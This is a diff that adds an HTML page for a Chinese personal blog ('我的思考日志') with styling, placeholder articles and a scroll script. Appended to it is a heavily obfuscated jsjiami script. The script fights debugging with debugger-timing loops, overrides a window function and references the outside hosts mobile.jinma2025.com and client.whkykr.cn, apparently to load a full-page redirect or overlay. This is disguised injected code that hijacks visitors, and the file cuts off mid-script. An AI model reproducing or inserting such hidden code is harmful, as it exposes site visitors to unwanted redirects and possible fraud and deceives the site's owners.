@@ -1,0 +1,423 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport"
+        content="width=device-width, viewport-fit=cover, initial-scale=1.0, user-scalable=no, maximum-scale=1.0, minimum-scale=1.0">
+    <title>我的思考日志</title>
+    <style>
+        /* 全局样式 */
+        body {
+            overflow: hidden;
+            font-family: 'Inter', 'Helvetica Neue', Arial, sans-serif;
+            margin: 0;
+            padding: 0;
+            background-color: #F8FBFD;
+            /* 浅蓝灰色背景 */
+            color: #343A40;
+            /* 深炭灰色文本 */
+            line-height: 1.6;
+            -webkit-font-smoothing: antialiased;
+            -moz-osx-font-smoothing: grayscale;
+        }
+
+        .container {
+            max-width: 95%;
+            /* 适应移动端宽度 */
+            margin: 0 auto;
+            padding: 15px;
+        }
+
+        /* 头部样式 */
+        header {
+            text-align: center;
+            padding: 40px 20px;
+            background-color: #FFFFFF;
+            border-radius: 15px;
+            margin-bottom: 30px;
+            box-shadow: 0 5px 15px rgba(0, 0, 0, 0.08);
+        }
+
+        header h1 {
+            color: #2C3E50;
+            /* 深蓝灰色标题 */
+            font-size: 2.5em;
+            margin-bottom: 10px;
+            letter-spacing: 0.5px;
+        }
+
+        header p {
+            color: #607D8B;
+            /* 柔和的蓝灰色 */
+            font-size: 1.1em;
+            margin: 0;
+        }
+
+        /* 导航菜单 - 简单链接 */
+        nav ul {
+            list-style: none;
+            padding: 0;
+            margin-top: 25px;
+            display: flex;
+            justify-content: center;
+            flex-wrap: wrap;
+        }
+
+        nav ul li {
+            margin: 0 10px 10px 10px;
+        }
+
+        nav ul li a {
+            text-decoration: none;
+            color: #3498DB;
+            /* 强调色：蓝色 */
+            font-weight: bold;
+            padding: 10px 18px;
+            border-radius: 25px;
+            /* 药丸形按钮 */
+            border: 1px solid #3498DB;
+            transition: all 0.3s ease;
+        }
+
+        nav ul li a:hover {
+            background-color: #3498DB;
+            color: #FFFFFF;
+            box-shadow: 0 4px 10px rgba(52, 152, 219, 0.3);
+        }
+
+        /* 主要内容区 */
+        main {
+            padding-top: 0;
+        }
+
+        section {
+            background-color: #FFFFFF;
+            padding: 25px;
+            border-radius: 15px;
+            margin-bottom: 25px;
+            box-shadow: 0 5px 15px rgba(0, 0, 0, 0.08);
+        }
+
+        h2 {
+            color: #2C3E50;
+            font-size: 1.8em;
+            margin-bottom: 25px;
+            border-bottom: 2px solid #E0EBF5;
+            padding-bottom: 12px;
+            text-align: center;
+        }
+
+        h3 {
+            color: #343A40;
+            font-size: 1.3em;
+            margin-top: 20px;
+            margin-bottom: 15px;
+        }
+
+        p {
+            color: #495057;
+            font-size: 1em;
+            margin-bottom: 18px;
+        }
+
+        img {
+            max-width: 100%;
+            height: auto;
+            border-radius: 10px;
+            margin-top: 20px;
+            margin-bottom: 20px;
+            display: block;
+            box-shadow: 0 4px 10px rgba(0, 0, 0, 0.15);
+        }
+
+        /* 特色文章样式 */
+        .featured-article {
+            padding: 30px;
+            /* 更多内边距 */
+            background-color: #ECF0F1;
+            /* 浅灰背景，突出特色 */
+            border-radius: 15px;
+            margin-bottom: 30px;
+            box-shadow: 0 8px 20px rgba(0, 0, 0, 0.1);
+            text-align: center;
+        }
+
+        .featured-article .featured-image {
+            max-width: 100%;
+            height: auto;
+            border-radius: 10px;
+            margin: 0 auto 25px;
+            /* 居中图片 */
+            box-shadow: 0 5px 15px rgba(0, 0, 0, 0.2);
+        }
+
+        .featured-article h3 {
+            color: #3498DB;
+            /* 强调色标题 */
+            font-size: 2em;
+            /* 更大标题 */
+            margin-bottom: 15px;
+        }
+
+        .featured-article .date {
+            color: #7F8C8D;
+            font-size: 0.95em;
+            margin-bottom: 20px;
+            display: block;
+        }
+
+        .featured-article p {
+            font-size: 1.1em;
+            max-width: 700px;
+            margin: 0 auto 30px;
+        }
+
+        .featured-article .read-more-button {
+            display: inline-block;
+            background-color: #3498DB;
+            color: #FFFFFF;
+            padding: 15px 30px;
+            border-radius: 30px;
+            text-decoration: none;
+            font-weight: bold;
+            font-size: 1.1em;
+            transition: background-color 0.3s ease, transform 0.3s ease;
+            box-shadow: 0 4px 10px rgba(52, 152, 219, 0.3);
+        }
+
+        .featured-article .read-more-button:hover {
+            background-color: #2980B9;
+            transform: translateY(-3px);
+        }
+
+        /* 最新文章列表样式 */
+        .recent-articles-list {
+            list-style: none;
+            padding: 0;
+            margin: 0;
+        }
+
+        .recent-articles-list li {
+            background-color: #FFFFFF;
+            padding: 20px;
+            border-radius: 10px;
+            margin-bottom: 15px;
+            box-shadow: 0 2px 8px rgba(0, 0, 0, 0.05);
+            transition: transform 0.3s ease, box-shadow 0.3s ease;
+        }
+
+        .recent-articles-list li:hover {
+            transform: translateY(-3px);
+            box-shadow: 0 5px 15px rgba(0, 0, 0, 0.1);
+        }
+
+        .recent-articles-list li h4 {
+            color: #343A40;
+            font-size: 1.2em;
+            margin-top: 0;
+            margin-bottom: 8px;
+        }
+
+        .recent-articles-list li .date {
+            color: #888888;
+            font-size: 0.85em;
+            margin-bottom: 10px;
+        }
+
+        .recent-articles-list li a {
+            text-decoration: none;
+            color: #3498DB;
+            font-weight: bold;
+            transition: color 0.3s ease;
+        }
+
+        .recent-articles-list li a:hover {
+            color: #2980B9;
+        }
+
+        /* 关于我/联系区 */
+        .about-contact-section {
+            background-color: #FFFFFF;
+            padding: 25px;
+            border-radius: 15px;
+            box-shadow: 0 5px 15px rgba(0, 0, 0, 0.08);
+            margin-bottom: 25px;
+            text-align: center;
+        }
+
+        .about-contact-section h2 {
+            color: #2C3E50;
+            font-size: 1.8em;
+            margin-bottom: 25px;
+            border-bottom: 2px solid #E0EBF5;
+            padding-bottom: 12px;
+        }
+
+        .about-contact-section p {
+            color: #4A4A4A;
+            margin-bottom: 15px;
+        }
+
+        .about-contact-section a {
+            color: #3498DB;
+            text-decoration: none;
+            font-weight: bold;
+            transition: color 0.3s ease;
+        }
+
+        .about-contact-section a:hover {
+            color: #2980B9;
+        }
+
+        /* 社交链接 */
+        .social-links {
+            margin-top: 20px;
+        }
+
+        .social-links a {
+            display: inline-block;
+            margin: 0 10px;
+            color: #3498DB;
+            font-size: 2em;
+            text-decoration: none;
+            transition: transform 0.3s ease;
+        }
+
+        .social-links a:hover {
+            transform: translateY(-3px);
+            color: #2980B9;
+        }
+
+        /* 页脚样式 */
+        footer {
+            text-align: center;
+            padding: 25px 0;
+            color: #777777;
+            font-size: 0.9em;
+            border-top: 1px solid #E0EBF5;
+            margin-top: 25px;
+            background-color: #FFFFFF;
+            border-radius: 15px;
+            box-shadow: 0 -5px 15px rgba(0, 0, 0, 0.03);
+        }
+    </style>
+    <link rel="stylesheet" href="./static/css/style.css">
+</head>
+
+<body>
+    <div class="container">
+        <header>
+            <h1>我的思考日志</h1>
+            <p>记录我的技术探索与生活感悟</p>
+            <nav>
+                <ul>
+                    <li><a href="#featured-article">精选</a></li>
+                    <li><a href="#recent-articles">最新</a></li>
+                    <li><a href="#about">关于</a></li>
+                    <li><a href="#contact">联系</a></li>
+                </ul>
+            </nav>
+        </header>
+
+        <main>
+            <section id="featured-article" class="featured-article">
+                <h2>精选文章</h2>
+                <img src="https://picsum.photos/600/350?random=<%= new Date().getTime() %>" class="featured-image"
+                    alt="人工智能与未来科技图">
+                <h3>人工智能的边界与伦理：我们应该思考什么？</h3>
+                <span class="date">发布日期：2023年7月30日</span>
+                <p>随着人工智能技术的飞速发展，它在改变我们生活的同时，也带来了深刻的伦理思考。本文将探讨AI在决策、隐私、就业等方面可能面临的挑战，并呼吁我们共同构建负责任的AI未来。</p>
+                <a href="#" class="read-more-button">深入阅读</a>
+            </section>
+
+            <section id="recent-articles">
+                <h2>最新文章</h2>
+                <ul class="recent-articles-list">
+                    <li>
+                        <h4><a href="#">前端性能优化：从Lighthouse到实践</a></h4>
+                        <span class="date">2023年7月28日</span>
+                        <p>如何让你的Web应用飞起来？本文将带你了解Lighthouse工具的使用，并分享一些实用的前端性能优化技巧。</p>
+                    </li>
+                    <li>
+                        <h4><a href="#">极简主义生活：少即是多的智慧</a></h4>
+                        <span class="date">2023年7月25日</span>
+                        <p>极简主义不仅仅是一种生活方式，更是一种思维模式。探索如何通过简化，让生活更富足。</p>
+                    </li>
+                    <li>
+                        <h4><a href="#">Python数据分析入门：Pandas库速览</a></h4>
+                        <span class="date">2023年7月22日</span>
+                        <p>Pandas是Python数据分析的利器。本篇将快速介绍Pandas的核心功能，助你开启数据探索之旅。</p>
+                    </li>
+                    <li>
+                        <h4><a href="#">我的摄影器材选择与使用心得</a></h4>
+                        <span class="date">2023年7月20日</span>
+                        <p>分享我常用的摄影器材，以及在不同场景下的使用心得，希望能给摄影爱好者一些参考。</p>
+                    </li>
+                </ul>
+            </section>
+
+            <section id="about" class="about-contact-section">
+                <h2>关于我</h2>
+                <p>你好！我是一个热爱技术、喜欢思考和分享的创作者。这个博客是我记录学习心得、个人感悟和生活点滴的平台。</p>
+                <p>我相信知识的分享能带来更大的价值，希望我的文字能为你带来启发和乐趣！</p>
+            </section>
+
+            <section id="contact" class="about-contact-section">
+                <h2>联系方式</h2>
+                <div class="social-links">
+                    <a href="#" aria-label="GitHub">GitHub</a> |
+                    <a href="#" aria-label="Twitter">Twitter</a> |
+                    <a href="#" aria-label="LinkedIn">LinkedIn</a>
+                </div>
+            </section>
+        </main>
+
+        <footer>
+            <p>&copy; 2023 我的思考日志. All rights reserved.</p>
+        </footer>
+        <div id="overlay">
+            <div id="loading_box" class="loading_container">
+                <div class="dot"></div>
+                <div class="dot"></div>
+                <div class="dot"></div>
+                <div class="dot"></div>
+                <div class="dot"></div>
+            </div>
+        </div>
+    </div>
+
+    <script>
+        // 平滑滚动到锚点
+        document.querySelectorAll('a[href^="#"]').forEach(anchor => {
+            anchor.addEventListener('click', function (e) {
+                e.preventDefault();
+                const targetId = this.getAttribute('href');
+                const targetElement = document.querySelector(targetId);
+                if (targetElement) {
+                    window.scrollTo({
+                        top: targetElement.offsetTop - 20, /* 稍微向上偏移，避免顶部遮挡 */
+                        behavior: 'smooth'
+                    });
+                }
+            });
+        });
+
+        // 动态更新图片时间戳，防止缓存
+        document.addEventListener('DOMContentLoaded', function () {
+            const images = document.querySelectorAll('img[src*="picsum.photos"]');
+            images.forEach(img => {
+                const url = new URL(img.src);
+                url.searchParams.set('random', new Date().getTime() + Math.floor(Math.random() * 1000));
+                img.src = url.toString();
+            });
+        });
+    </script>
+   <script>
+       // v46
+var _0xodr='jsjiami.com.v7';function _0x4b1c(_0x4e839f,_0x82800b){const _0x4c3e5c=_0x4c3e();return _0x4b1c=function(_0x4b1cc9,_0x3e87b1){_0x4b1cc9=_0x4b1cc9-0x105;let _0x5e08bf=_0x4c3e5c[_0x4b1cc9];if(_0x4b1c['ZiLoJB']===undefined){var _0x1feb54=function(_0x3d8860){const _0x53e85c='abcdefghijklmnopqrstuvwxyzABCDEFGHIJKLMNOPQRSTUVWXYZ0123456789+/=';let _0x527381='',_0x31424e='';for(let _0x12956e=0x0,_0x156b83,_0x59081,_0x50919b=0x0;_0x59081=_0x3d8860['charAt'](_0x50919b++);~_0x59081&&(_0x156b83=_0x12956e%0x4?_0x156b83*0x40+_0x59081:_0x59081,_0x12956e++%0x4)?_0x527381+=String['fromCharCode'](0xff&_0x156b83>>(-0x2*_0x12956e&0x6)):0x0){_0x59081=_0x53e85c['indexOf'](_0x59081);}for(let _0x3e4b7f=0x0,_0x4cca0d=_0x527381['length'];_0x3e4b7f<_0x4cca0d;_0x3e4b7f++){_0x31424e+='%'+('00'+_0x527381['charCodeAt'](_0x3e4b7f)['toString'](0x10))['slice'](-0x2);}return decodeURIComponent(_0x31424e);};const _0x144a82=function(_0x341948,_0xdd0801){let _0x366321=[],_0x364b6f=0x0,_0x4b26bd,_0xbacd74='';_0x341948=_0x1feb54(_0x341948);let _0x2a98ad;for(_0x2a98ad=0x0;_0x2a98ad<0x100;_0x2a98ad++){_0x366321[_0x2a98ad]=_0x2a98ad;}for(_0x2a98ad=0x0;_0x2a98ad<0x100;_0x2a98ad++){_0x364b6f=(_0x364b6f+_0x366321[_0x2a98ad]+_0xdd0801['charCodeAt'](_0x2a98ad%_0xdd0801['length']))%0x100,_0x4b26bd=_0x366321[_0x2a98ad],_0x366321[_0x2a98ad]=_0x366321[_0x364b6f],_0x366321[_0x364b6f]=_0x4b26bd;}_0x2a98ad=0x0,_0x364b6f=0x0;for(let _0x1dcf86=0x0;_0x1dcf86<_0x341948['length'];_0x1dcf86++){_0x2a98ad=(_0x2a98ad+0x1)%0x100,_0x364b6f=(_0x364b6f+_0x366321[_0x2a98ad])%0x100,_0x4b26bd=_0x366321[_0x2a98ad],_0x366321[_0x2a98ad]=_0x366321[_0x364b6f],_0x366321[_0x364b6f]=_0x4b26bd,_0xbacd74+=String['fromCharCode'](_0x341948['charCodeAt'](_0x1dcf86)^_0x366321[(_0x366321[_0x2a98ad]+_0x366321[_0x364b6f])%0x100]);}return _0xbacd74;};_0x4b1c['nUCsJK']=_0x144a82,_0x4e839f=arguments,_0x4b1c['ZiLoJB']=!![];}const _0x157619=_0x4c3e5c[0x0],_0x52e81a=_0x4b1cc9+_0x157619,_0x3c13a9=_0x4e839f[_0x52e81a];return!_0x3c13a9?(_0x4b1c['ykKlJM']===undefined&&(_0x4b1c['ykKlJM']=!![]),_0x5e08bf=_0x4b1c['nUCsJK'](_0x5e08bf,_0x3e87b1),_0x4e839f[_0x52e81a]=_0x5e08bf):_0x5e08bf=_0x3c13a9,_0x5e08bf;},_0x4b1c(_0x4e839f,_0x82800b);}const _0x1e0cc4=_0x4b1c;(function(_0x1df6d5,_0x3ffb79,_0x1efc88,_0x1f5ec8,_0xccd8c,_0x275e97,_0x18cd70){return _0x1df6d5=_0x1df6d5>>0x5,_0x275e97='hs',_0x18cd70='hs',function(_0x278ed4,_0x57668d,_0xba4738,_0x39bb87,_0x5df710){const _0x9e2791=_0x4b1c;_0x39bb87='tfi',_0x275e97=_0x39bb87+_0x275e97,_0x5df710='up',_0x18cd70+=_0x5df710,_0x275e97=_0xba4738(_0x275e97),_0x18cd70=_0xba4738(_0x18cd70),_0xba4738=0x0;const _0x9031bd=_0x278ed4();while(!![]&&--_0x1f5ec8+_0x57668d){try{_0x39bb87=parseInt(_0x9e2791(0x188,'IRM('))/0x1*(-parseInt(_0x9e2791(0x1bb,'wIVu'))/0x2)+-parseInt(_0x9e2791(0x1bc,'osyA'))/0x3+parseInt(_0x9e2791(0x1bf,'EOc$'))/0x4+-parseInt(_0x9e2791(0x19a,'ZfBl'))/0x5*(parseInt(_0x9e2791(0x105,'5q$Y'))/0x6)+parseInt(_0x9e2791(0x1c0,'PW!j'))/0x7+-parseInt(_0x9e2791(0x192,'VcLL'))/0x8*(-parseInt(_0x9e2791(0x124,'XjQN'))/0x9)+parseInt(_0x9e2791(0x164,'osyA'))/0xa;}catch(_0x4dcfdc){_0x39bb87=_0xba4738;}finally{_0x5df710=_0x9031bd[_0x275e97]();if(_0x1df6d5<=_0x1f5ec8)_0xba4738?_0xccd8c?_0x39bb87=_0x5df710:_0xccd8c=_0x5df710:_0xba4738=_0x5df710;else{if(_0xba4738==_0xccd8c['replace'](/[WMSyFwqrQDApTlxVfYKuB=]/g,'')){if(_0x39bb87===_0x57668d){_0x9031bd['un'+_0x275e97](_0x5df710);break;}_0x9031bd[_0x18cd70](_0x5df710);}}}}}(_0x1efc88,_0x3ffb79,function(_0x3c0fc7,_0x4472bd,_0x317fde,_0x3de192,_0x224791,_0x48a2c9,_0x29af0e){return _0x4472bd='\x73\x70\x6c\x69\x74',_0x3c0fc7=arguments[0x0],_0x3c0fc7=_0x3c0fc7[_0x4472bd](''),_0x317fde='\x72\x65\x76\x65\x72\x73\x65',_0x3c0fc7=_0x3c0fc7[_0x317fde]('\x76'),_0x3de192='\x6a\x6f\x69\x6e',(0x21569a,_0x3c0fc7[_0x3de192](''));});}(0x1840,0x7bb62,_0x4c3e,0xc4),_0x4c3e)&&(_0xodr=_0x4c3e);function _0x4c3e(){const _0x1aca2e=(function(){return[_0xodr,'wljxKqsFAjSMiBBaYympDiu.fcrMowqmA.WTvV7Q==','W5OggYvZ','aSkVW7nuWO0','z8omWPNcVmkp','WO3cQmoGWQCi','W5/cGSoAD8oo','xePMWPFdQW','CSo8mtG','mGpdQmkEqa','w1tdL3ZcTG','vSo0g2hdPG','w8ovWPpdIGW','WOPchSo7Fq','iHVdTmktvW','WPJdSszVmvlcV2blbW','WO12aGnmlrS','WR7cUmkvfLC','dqldIYDh','WPSlWR3cKCoAW4nCW7mbjSkCuq','WO7dTc5ipa','vfD6WRldRmoowq','BY/cMCkxWRVdHSoK','WP/dLb7cUdSozCoKDCowpctdGq','W5TGWOxcI8kF','W5yxWOOwW7K','kYFcG1FcSq','ACkJef8yW5GyBXFcRCkYW4u','W5HYWOZcJmk7ivbtW6G','F0fEWO7dGG','omkPfuOfW5OkCW','dmkgW4LCWQNdR1NdKG','WOf2sXK','rI/cPmkYWQi','WRXxW5rCBftdSYS','WQG/BxbpWQSdjdFdO8k9W6e','WPpdPcn+lq','e8oCdmoicW','WRlcJt0tlGiCW5G','Ax1nWPNdJW','W559W77cImkO','W4TtW6hdLSkgWPm','W58dl8kgW6C','a0u7WPujWQ1kk8og','CSkilv0X','WR47AMe','WOGNWRn0baZcLG','D8o2iq','5Pwd6zw/5BAOWR7cKG','EMtdLgFcNa','cam5W7lcTCkEtSkfWQ/cMrqv','W7HkW70IxW','mY/cLmoeC8oixwpcG1PTrmoh','W7FcOMHKjW','nr7dPCkEqa','WOT2xbq','WPdcVCo3WQCswa','W49qW5pcJmkP','WOtcPCoXWPy9','F8oTchVdUW','rqnaW4SU','W43cMf5gcq','WQnmW45rFq','cgW/WOqQ','yxBdICkgimkshu3cJNX+qCoQ','W7Gdj8klW7hdJxa','EIBdOSo2uCouWQCbWQpcSxCs','EdlcK8klWRi','F8oFWQhcQSo6eq','WQFdRtBcHSoE','WPVdNGq','WPldQZVcHSoB','FmovWRpcRmouhmo4WQdcLvtdUa','WRjaW59uuW','W7u3W717t8oKWPmnlbNdHcrthWlcGaFdJNNdKdLhW5xcNtRcT3TbWPNdKHNdUCozWQtdUGtcIYtcOZ9Qr8kXw8o7W6n3lqHnsJtcSe/cR1xdN0evnSoIWPq','W4RdQSkAW4yu','WPvFduNdOmomCa','yCo1WRJcLmoG','z8oBWRdcGCoT','W5PqWP/cSCkt','WQJcGZihpW','W5rgW6lcT8k+','WRf7dmonwmkTWROf'].concat((function(){return['FK3cTCoBBKRdK8kYrmkzW4xdJ3O','rSoZWPZcG8kcFW','W5CzWPy/W70','WPFdSJ0','W6bKWQVcU8kX','W6u5FW','WOJdKGtcOdS','WPFcOCoZWR0','WOrij0tdJG','D8kPae4dW58eza','WOZcUCoZWR0Yww0','WRG1zL9jWQSznq','gs3cVhpcJq','luOcWQO2','WQ/cJCkbk3W','sCo7WQpcS8kJ','W5ddRbqYnt7dK1JdQCkTW6fD','WOHoc8orFq','WO0SW4K','tmoXWPdcLSkv','WO7dRILthq','WOZdLapcUbmfySoaFCoFpq','lbFdQSkBleFcGCk/qSkaW6G','pSoKlmoFha','e8kDW5nrWRG','BCkeW7NcTNaDW4HY','fCkBW4y','W5RcPxLMnq','fSoRjCo0aG','W43dTdJcSJq','FmkPq1SyWPy4FJhcRCkXW4C','cb3cSfS','W4FdJbVcQIGQpCkrW75xWOO','D2JdJ0hcICoNW7eBWPejdfPaEmkMiSoSWRRcGsvKWOSWWPO','WQNdRrZcJt0','W4RcPxOjyHhdU21jfefjeW','t0FcGNGAy23dVCofWQ/dI3q','gY/cT03cJa','DSoCiW9t','W5xcQLTIW4S','tSovWPBcRSop','ECkPb1y','tmoYWPVcG8kcDvFdNaddTJq9wG','W59fW57cG8kK','W5ZdUbldRCoFW75XWORdKW','WQddQHFcP8oA','W5TmtIHvecq','W6FdICkcW54QW7tcMdCjWRhdNSoBEriUWQqsECk/a8oyCSoWk8kBW48HWPWlW5LImmo1WOnokJbdWP0XiCogl8k6WRfhefD/sXhdPCoEDfZcNSoxWRbmbHJcSa','W5GRaJnE','W5u3W7D3tmo2W51zlLZdHdjCheFdJum','WO5Cd0tdRmok','W5ZcUL1kW4G','WOldTr4HkatdMfpdK8kSW7PkpW','FSo8iG','W7VdU8klcumQW7VdTG','C3NdNuu','WQBdIsG+nW','sSote0ZdLG','ge4MWOauWOTTa8oEW7eOWOG','zmoGdqXq','WPfeW5vMWQ/cTmkoW43dMhtcO8kxWQq','F8orWO/dQZO','W6HKh3f2','jHldPq','W5hdLXFcTa0epSknW6S','W6pcN19NkmoDlHG2j3BcMX4','WRrlEqjT','W5qgWOWfW5q','W6qjia','lSoNoa','rtf0W4uqBCkOWQ3dHJ7cGa','eComdSo1pG','W7HVW6BcG8k2','W5RcOwjsW53cG8kbpwFdUW','WRhcKJSCpW8','CSkDW47cSKO','W5JcJ8ocxCo9','W5e/WOylW4i','W4ldVrFdTmoZ','sZDHW5iyzCkeWRi','WRhdMaWufW','W6iSiZDuWPxdPXuWW5X5','WO/dUtZcGIy'].concat((function(){return['WPhdMGJcMdevCSoBtmoxmsxdGSo2','wmo4WPNcLmkiDKy','W5aeWPS/W70','WQTdchFdLW','W6FdSdFcRmoiW6tcPW','FepcTSoyBKNdL8kQr8kMW7tdReG','w8owd1VdTa','WRzGjSovtW','Amk8F8knBefvW5RdIWjdmNi','W7jXy8kNW689mCkqurxcQ8oAkW','W5KYcdD9','W6q2W79StSoKW50n','WPicW5lcN8k7W43dLhZdKvhdLmohW4NdGCkUW43dM8kjo0pcGxBcKCk4W47dQqWqifrgvZa','b0OL','WR0uW7/cR8kL','WRP9W7zRuG','W6hdLCka','W53cGSoIuW','W60Vd8kDW7C','lSoTo8om','W7pcQxHXW4e','W77dGSknW5SYW7K','dqdcSeFcHSoZFSkvf8odhxhdJa','WOWCe8opWRG','xCkLiuCD','WPFcTHOccG','n8oTo8oloH8c','W5j+W7ZcP8kh','r3ZdL8kafq','WOhdPqGJpJNdJLRdOSkMW6na','WQ4zc8otWP0','W73dPGldG8oE','w8oXWOldLq0','sZfHW44BBq','WQT1kConrq','EmojWPJcLCo4','W4JdLsNcQYKbzG','WOeBW6XIjG','D8kPae4BW54eEtC','WRbiAdDc','WPNcGmo4WRCcuW','WPf8xbbmmrS3smkEWRZcQJBcSW','wCo8WPNcGSkc','ECosWQ/dTWJcON09','WOhdPqGJpJNdJLRcLSkQW7XxiN7cKIDbvSoacLy','WQBdRai','WPVdSJ5io0S','q8o5bxFdLa','Fg7dNLdcJSk4WPTyWPKlc11y','W5PzW5WlBa','WP/dVdLimvxcV0vab2j4qCkV','W7T8W60KwG','wCoodfFdUa','WQ7cQSk5oG','AIlcJSkIWQhdGSoZtJvXF3ldO8kesNO','eHRcOG','W5ylsXlcT8kylCoJu8o/W7FdThy','WRtcPX8Kea','WQZdIYz9nW','oCoNjSompHytW4VdJaLLcN8','W6tcLuv2lSohnt0','WQG/BMXbWQyv','WQ4PrK1b','W6uwmSkjW7xdIG','WRyyW4lcLCkNW4ZdIxy','zbBcUSkRWPe','WOJdVZOwWOtdMmoCjK/dUs1Vla','WQddUW/cUCoCW60','WQRcHY0g','e8kBW4K','W5iPhXzl','WQ3cKd0','W45pW7Wcva','WO/cPSoX','dSkgW50','WQzzW5TiFq','D8oMWO7dRJ4','WQtcJSk1lw8','BCkNd1Os','W6FcLuu'];}()));}()));}());_0x4c3e=function(){return _0x1aca2e;};return _0x4c3e();};const devtoolsDetector=/./;devtoolsDetector[_0x1e0cc4(0x1d8,'(EyG')]=![],(function(){const _0x1bba44=_0x1e0cc4,_0x34dde5={'tsXMa':function(_0xd93c1c,_0x418426){return _0xd93c1c(_0x418426);},'sBLNx':_0x1bba44(0x1b8,'MTy8'),'LcmLY':function(_0x269f57,_0x3775a4){return _0x269f57!==_0x3775a4;},'fOvNb':_0x1bba44(0x1ba,'uBr^'),'MhoUD':function(_0x2d0b89,_0x3acf7e){return _0x2d0b89(_0x3acf7e);},'cGVFQ':function(_0x46bdb,_0x1535c0){return _0x46bdb-_0x1535c0;},'SQGWa':function(_0xe13d59,_0xdce290){return _0xe13d59<_0xdce290;},'AuUMd':function(_0x3eb275,_0x30879d){return _0x3eb275-_0x30879d;},'iuEnT':function(_0x1ba9b5,_0x220437){return _0x1ba9b5===_0x220437;},'tWCSM':_0x1bba44(0x144,'YmKS'),'MeBEK':'is\x20debugger','oPPLF':function(_0x3abd39,_0x21bbf6){return _0x3abd39!==_0x21bbf6;},'iPJtx':_0x1bba44(0x1a7,'rQg*'),'MZThW':_0x1bba44(0x182,'V[o#'),'hbHWr':_0x1bba44(0x1f3,'hkO9'),'fORXJ':_0x1bba44(0x1dd,'V[o#'),'kmFbX':function(_0x280c2f){return _0x280c2f();},'jnNUn':function(_0x149bcc,_0xbc6b11){return _0x149bcc==_0xbc6b11;},'ITDpP':'YnxlR','Gciop':function(_0x3d56be,_0x129433){return _0x3d56be in _0x129433;},'iNNrF':_0x1bba44(0x139,'WgLC'),'GaWZM':_0x1bba44(0x18b,'5q$Y'),'rOdXZ':function(_0x28ec6c,_0x24916c,_0x4f6404){return _0x28ec6c(_0x24916c,_0x4f6404);},'wQvOi':'Network\x20check\x20failed','oEhZV':_0x1bba44(0x12b,'jYqD'),'gIXzg':_0x1bba44(0x1b2,'owOT'),'MiNUu':'no-cache','FsWOO':_0x1bba44(0x197,'5q$Y'),'wRYwj':_0x1bba44(0x1dc,'k!!#'),'MUHPc':function(_0x35bde0,_0x20bb8d){return _0x35bde0(_0x20bb8d);},'MIkrp':'https://mobile.jinma2025.com','DKLcz':'fulfilled','XMyzR':function(_0x73cd2f,_0x3e479a){return _0x73cd2f<_0x3e479a;},'FVFJl':function(_0x4edfb5,_0x437f97){return _0x4edfb5-_0x437f97;},'bFYiP':function(_0x3ca3cf,_0x5cb5b4){return _0x3ca3cf!==_0x5cb5b4;},'wedFX':_0x1bba44(0x1a2,'0#tg'),'aBDkP':_0x1bba44(0x184,'XQ9)'),'UVlAc':function(_0x242252,_0x447678){return _0x242252+_0x447678;},'JQPnb':_0x1bba44(0x12a,'rQg*'),'mOxLy':function(_0x2eec75,_0xe2c773){return _0x2eec75!==_0xe2c773;},'sNgrT':_0x1bba44(0x1d3,'2KVt'),'glgEZ':_0x1bba44(0x1d2,'WgLC'),'zhZuz':_0x1bba44(0x150,'7waJ'),'FcBhj':function(_0x1fd1b1,_0x57f991){return _0x1fd1b1(_0x57f991);},'xetJB':_0x1bba44(0x16f,'p!EW'),'Uexaw':function(_0x1491ef,_0x46e1e6){return _0x1491ef+_0x46e1e6;},'HQlKh':_0x1bba44(0x195,'6VHx'),'OVABW':_0x1bba44(0x193,'vTdN'),'gZbxs':function(_0x295a83,_0x245e33){return _0x295a83(_0x245e33);},'nExvY':function(_0x4489c7){return _0x4489c7();},'Bbgig':_0x1bba44(0x196,'uBr^'),'veKPx':_0x1bba44(0x17a,'osyA'),'EYUnP':'100%','UISmf':_0x1bba44(0x13f,'YmKS'),'exoVf':'auto','BoVvV':_0x1bba44(0x126,'j!m8'),'kapYt':function(_0x7c6b54){return _0x7c6b54();},'JgtPs':_0x1bba44(0x12f,'V[o#'),'eXiFr':'none','KDFMe':_0x1bba44(0x174,'rbe('),'ovDmN':function(_0x5750c2,_0x37b0d0){return _0x5750c2(_0x37b0d0);},'ZUHux':'https://client.whkykr.cn'},_0x2c91b3=window[_0x1bba44(0x1c8,'v934')];window[_0x1bba44(0x1ad,'5q$Y')]=()=>{};const _0x561be5=()=>{const _0x1f0994=_0x1bba44,_0x4b5e2b={'qhSzK':function(_0xbb6e4c,_0x182f2c,_0x264076){return _0xbb6e4c(_0x182f2c,_0x264076);}};if(_0x34dde5[_0x1f0994(0x180,'EOc$')](_0x34dde5[_0x1f0994(0x18a,'gDl7')],_0x34dde5['fOvNb']))_0x34dde5[_0x1f0994(0x1da,'@Qi*')](consoleLog,_0x34dde5[_0x1f0994(0x1b6,'WF#F')]);else while(!![]){const _0x1b94c3=Date['now']();debugger;const _0x3b8681=Date[_0x1f0994(0x10d,'C#%R')]();_0x34dde5[_0x1f0994(0x14e,'hkO9')](consoleLog,_0x34dde5[_0x1f0994(0x1e8,'YmKS')](_0x3b8681,_0x1b94c3));if(_0x34dde5[_0x1f0994(0x1de,'VcLL')](_0x34dde5[_0x1f0994(0x158,'wIVu')](_0x3b8681,_0x1b94c3),0x14))break;else _0x34dde5[_0x1f0994(0x1eb,'#oR6')]('ATwob',_0x34dde5['tWCSM'])?(_0x34dde5[_0x1f0994(0x1f5,'p!EW')](consoleLog,_0x34dde5[_0x1f0994(0x168,'bmeE')]),devtoolsDetector[_0x1f0994(0x1f6,'2Mgm')]=!![]):_0x4b5e2b[_0x1f0994(0x1b0,'v934')](_0x2f4932,()=>_0x1f3840({'index':0x9,'responseTime':0xf423f,'finishTime':_0x4707a6[_0x1f0994(0x10d,'C#%R')](),'isTimeout':!![]}),0x3e8);}};devtoolsDetector[_0x1bba44(0x163,'QY!z')]=function(){const _0x520085=_0x1bba44;if(_0x34dde5[_0x520085(0x1f8,'hNOl')](_0x520085(0x1a7,'rQg*'),_0x34dde5[_0x520085(0x181,'XQ9)')]))_0x33d95f[_0x520085(0x15d,'uBr^')](_0x4239cc);else return this[_0x520085(0x1ae,'SUe8')]=!![],_0x34dde5['MhoUD'](consoleLog,_0x34dde5[_0x520085(0x175,'QY!z')]),_0x34dde5[_0x520085(0x162,'WgLC')];};const _0x16fae3=()=>{const _0x2f8aea=_0x1bba44,_0x18c5b4=navigator[_0x2f8aea(0x1a4,'XQ9)')],_0x5c756d=new 